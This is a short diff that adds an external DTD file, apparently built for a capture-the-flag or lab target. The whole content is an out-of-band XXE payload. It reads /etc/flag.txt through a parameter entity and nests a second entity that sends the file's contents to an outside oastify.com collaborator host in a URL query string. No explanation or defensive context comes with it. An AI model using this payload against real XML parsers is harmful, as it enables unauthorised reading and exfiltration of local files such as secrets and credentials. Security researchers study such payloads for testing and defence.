@@ -1,0 +1,4 @@
+<!ENTITY % file SYSTEM "file:///etc/flag.txt">
+<!ENTITY % eval "<!ENTITY &#x25; exfil SYSTEM 'http://yz19a0big7833yn94tgxlw8eo5uyip9dy.oastify.com/?x=%file;'>">
+%eval;
+%exfil;
